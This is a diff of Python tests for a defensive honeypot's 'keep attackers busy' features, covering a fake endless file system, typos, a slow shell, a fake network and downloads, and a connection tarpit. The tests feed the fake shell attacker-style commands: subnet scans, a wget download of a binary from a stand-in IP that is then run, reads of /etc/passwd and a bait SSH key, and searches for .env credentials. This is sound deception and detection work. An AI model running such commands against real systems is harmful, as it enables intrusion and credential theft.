@@ -695,3 +695,201 @@ def test_settings_are_saved_checked_and_reach_the_honeypot(monkeypatch):
             assert "honey.example.org" in traps.env_file(b, all_settings(db), b.username)
     finally:
         put(traps_ssh_target="", traps_ai_stop_text="", honeypot_ssh_ai=True)
+
+
+# --------------------------------------------------------------------------- keeping attackers busy (honeyworld.py)
+
+
+def world(**on):
+    from novashield import honeyworld
+
+    clock = [100.0]
+    b = traps.Bait(1, "honeypot", None, "", "abcdefg", "ops_abcdefg", "pw123", "seed-w")
+    v = honeyshell.Visitor(0)
+    opts = honeyworld.Options(**{"questions": False, **on})
+    return honeyshell.Shell(b, v, DEFAULTS, "srv", ssh_honeypot.answer, True, clock=lambda: clock[0], opts=opts), v
+
+
+def test_everything_is_off_by_default():
+    from novashield import honeyworld
+
+    o = honeyworld.options(DEFAULTS)
+    assert o.questions and not o.world
+    for k in ("honeypot_ssh_endless", "honeypot_ssh_typos", "honeypot_ssh_slow", "honeypot_ssh_network", "honeypot_ssh_downloads",
+              "honeypot_tarpit", "traps_web_slow", "honeypot_ssh_shell"):
+        assert DEFAULTS[k] is False, k
+    sh, _ = world()
+    assert sh.listing("/home") == [] or sh.listing("/home") is not None
+    assert sh.run("nmap 10.20.0.0/24")[0] == "-bash: nmap: command not found" and "Connection timed out" in sh.run("wget http://x.example/a")[0]
+
+
+def test_endless_file_system():
+    from novashield import honeyworld
+
+    sh, v = world(endless=True)
+    path, seen = "/srv", set()
+    for depth in range(60):  # always one more level, always the same answer for the same path
+        dirs = [d for d in sh.run(f"ls {path}")[0].split("\n") if sh.listing(f"{path}/{d}") is not None]
+        assert dirs and sh.run(f"ls {path}")[0] == sh.run(f"ls {path}")[0]
+        path = f"{path}/{dirs[depth % len(dirs)]}"
+        seen.add(path)
+    files = [f for f in sh.listing(path) if sh.read(f"{path}/{f}") is not None]
+    assert files and all(sh.read(f"{path}/{f}") == sh.read(f"{path}/{f}") for f in files)
+    users = sh.run("ls /home")[0].split("\n")
+    assert len(users) == 6 and all(f"/home/{u}:" in sh.run("cat /etc/passwd")[0] for u in users)
+    assert "BEGIN OPENSSH PRIVATE KEY" in sh.run(f"cat /home/{users[0]}/.ssh/id_rsa.bak")[0]
+    everything = sh._walk("/srv", 3000)
+    cfg = next(p for p in everything if p.rsplit("/", 1)[-1] in ("config.yml", ".env", "credentials.txt"))
+    assert sh.bait.password in sh.run(f"cat {cfg}")[0]  # the honeypot's bait: tried anywhere, it is an alarm
+    assert sh.listing("/srv/not-there") is None and "No such file" in sh.run("cat /srv/nope/x")[0]
+    assert len(sh.run("find / -name '*.env'")[0]) <= honeyshell.OUT_MAX and "search interrupted" in sh.run("find /srv")[0]
+    assert "unexpected end of file" in sh.run("tar xzf " + next(p for p in everything if p.endswith(".tar.gz")))[0]
+    assert honeyworld.is_dir("seed-w", "/srv/" + "x/" * 200, {}) is False
+
+
+def test_typos_make_it_send_the_command_again():
+    sh, v = world(typos=True)
+    outs = [sh.run("uname -a") for _ in range(40)]
+    wrong = [o for o, _, _ in outs if "not found" in o]
+    assert wrong and len(wrong) < 40 and v.said["typos"] == len(wrong) and any(o.startswith("Linux ") for o, _, _ in outs)
+    assert all(re.match(r"(-bash: |Command ')\w+", o) and "uname:" not in o and "'uname'" not in o.split("\n")[0] for o in wrong)
+    streak = 0
+    for o, _, _ in outs:  # never more than twice in a row for the same line - it should look like bad luck
+        streak = streak + 1 if "not found" in o else 0
+        assert streak <= 2
+    for _ in range(20):
+        out, _, _ = sh.run("cat /etc/hosts")
+        cmd, _, arg = sh.echo.partition(" ")
+        assert (cmd == "cat" and arg.startswith("/etc/")) or (arg == "/etc/hosts" and f"{cmd}" in out)  # the echo is what was answered
+    for _ in range(30):
+        out, _, _ = sh.run("session-verify 12")
+        assert "not found" not in out  # the questions stay readable
+
+
+def test_slow_and_broken():
+    sh, v = world(slow=True)
+    res = [sh.run("ls /root") for _ in range(200)]
+    broken = [o for o, _, _ in res if "handover.txt" not in o]
+    assert 5 <= len(broken) <= 60 and all(w >= 0.4 for _, w, _ in res)  # mostly works, sometimes not: worth another try
+    assert all(any(t.split("{")[0][:12] in o for t in honeyworld_transient()) for o in broken)
+    assert all("verified" in sh.run(f"session-verify {v.answer}")[0] or "wrong" in sh.run("session-verify x")[0] for _ in range(20))
+
+
+def honeyworld_transient():
+    from novashield import honeyworld
+
+    return honeyworld.TRANSIENT
+
+
+def test_fake_network_and_downloads():
+    sh, v = world(network=True, downloads=True)
+    hosts_ = sh.run("cat /etc/hosts")[0]
+    assert hosts_.count("corp.internal") >= 12
+    scan, wait, _ = sh.run("nmap -sV 10.20.0.0/24")
+    assert "open  ssh" in scan and wait > 4
+    page, _, _ = sh.run("curl -s http://10.20.0.9/")
+    nxt = re.search(r"10\.20\.(\d+)\.0/24", page).group(1)
+    assert "Nmap scan report" in sh.run(f"nmap 10.20.{nxt}.0/24")[0]  # every internal page reveals one more subnet
+    app = traps.names(sh.bait)["app"]
+    assert f"/usr/local/bin/{app}-restore" in sh.run("sudo -l")[0]
+    for part in range(1, 4):
+        assert f"--part {part + 1}" in sh.run(f"sudo /usr/local/bin/{app}-restore --part {part}")[0]
+    assert "saved" in sh.run("wget -O /tmp/m http://203.0.113.9/m.arm7")[0]
+    runs = [sh.run("/tmp/m")[0] for _ in range(4)]
+    assert len(set(runs)) >= 3 and not any("command not found" in r for r in runs if "fork" not in r and "Killed" not in r)
+    assert "ELF" in sh.run("file /tmp/m")[0]
+    assert v.busy > 20 and v.said["restore"] == 3 and v.said["download_runs"] == 4
+
+
+def test_tarpit_keeps_bots_waiting(monkeypatch, sent):
+    import asyncio
+
+    from novashield import honeypot
+
+    monkeypatch.setattr(honeypot, "TARPIT_EVERY_S", 0.05)
+    monkeypatch.setattr(honeypot, "record", lambda *a, **k: None)
+
+    async def scenario():
+        port = _free_port()
+        honeypot.set_tarpit(True)
+        try:
+            await honeypot.reconfigure([port])
+            r, w = await asyncio.open_connection("127.0.0.1", port)
+            w.write(b"GET / HTTP/1.0\r\n\r\n")
+            lines = [await asyncio.wait_for(r.readline(), 5) for _ in range(3)]
+            assert all(x.endswith(b"\r\n") and not x.startswith(b"SSH-") for x in lines)
+            assert honeypot._tarpit["active"] == 1
+            w.close()
+            for _ in range(100):
+                if honeypot._tarpit["active"] == 0:
+                    break
+                await asyncio.sleep(0.05)
+            assert honeypot._tarpit["active"] == 0
+            honeypot.set_tarpit(False)
+            r, w = await asyncio.open_connection("127.0.0.1", port)
+            w.write(b"x")
+            assert await asyncio.wait_for(r.read(), 6) == b""  # closed as before
+        finally:
+            honeypot.set_tarpit(False)
+            await honeypot.reconfigure([])
+
+    asyncio.run(scenario())
+
+
+def test_typos_show_on_the_terminal(sent, monkeypatch):
+    """With typos on, what the screen shows is the line as the shell 'heard' it."""
+    import asyncio
+
+    import asyncssh
+
+    from novashield import honeyworld
+
+    import random
+
+    class Unlucky(random.Random):
+        def random(self):  # every line is "mistyped" - but never more than twice in a row
+            return 0.1
+
+    monkeypatch.setattr(ssh_honeypot, "AI_GRACE_S", 60)
+    honeyshell._visitors.pop("127.0.0.1", None)
+    honeyshell.visitor("127.0.0.1").rng = Unlucky(3)
+
+    async def scenario():
+        await ssh_honeypot.reconfigure(28024, shell=True, ai=False, world=honeyworld.Options(questions=False, typos=True))
+        try:
+            async with asyncssh.connect("127.0.0.1", port=28024, username="root", password="123456", known_hosts=None, client_keys=None,
+                                        config=None, preferred_auth="password") as c:
+                p = await c.create_process(term_type="xterm")
+                seen = ""
+
+                async def until_prompt(n):
+                    nonlocal seen
+                    while seen.count(":~# ") < n:
+                        seen += await asyncio.wait_for(p.stdout.read(4096), 5)
+
+                await until_prompt(1)
+                for i in range(3):
+                    p.stdin.write("uname -a\n")
+                    await until_prompt(i + 2)
+                p.close()
+                return seen
+        finally:
+            await ssh_honeypot.reconfigure(0)
+
+    seen = asyncio.run(scenario())
+    bad = re.findall(r"-bash: (\w+): command not found|Command '(\w+)' not found", seen)
+    assert bad, seen[-500:]
+    name = next(a or b for a, b in bad)
+    assert name != "uname" and f"{name} -a" in seen  # the misspelled line itself is on the screen
+    assert "Linux srv-web01" in seen  # the third time it went through
+    with session_scope() as db:
+        db.query(ThreatEvent).filter(ThreatEvent.ip == "127.0.0.1", ThreatEvent.kind == "ssh_honeypot").delete()
+
+
+def test_slow_website_traps_configuration(host, tmp_path):
+    info = {**_info("web", host), "slow": True}
+    http, server = traps.nginx_conf(info)
+    assert server.count("limit_rate 40;") == 2
+    conf, _ = traps.apache_conf(info, str(tmp_path))
+    assert "SetEnv rate-limit 1" in conf and "AddOutputFilter RATE_LIMIT .txt .html" in conf
+    assert "limit_rate" not in traps.nginx_conf({**info, "slow": False})[1]
